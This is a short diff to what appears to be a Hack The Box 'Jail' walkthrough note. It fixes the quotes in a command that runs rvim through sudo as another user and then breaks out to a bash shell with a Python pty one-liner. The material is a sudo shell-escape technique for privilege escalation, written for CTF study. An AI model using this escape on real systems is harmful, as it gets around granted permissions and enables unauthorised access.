@@ -5,7 +5,7 @@
 
 ## Run vrim and excapse to shell
 * `sudo -u adm /usr/bin/rvim /var/www/html/jailuser/dev/jail.c`
-* `:python import pty; pty.spawn(“/bin/bash”);`
+* `:python import pty; pty.spawn("/bin/bash");`
 * More from https://reboare.github.io/htb/htb-jail.html
 
 Or
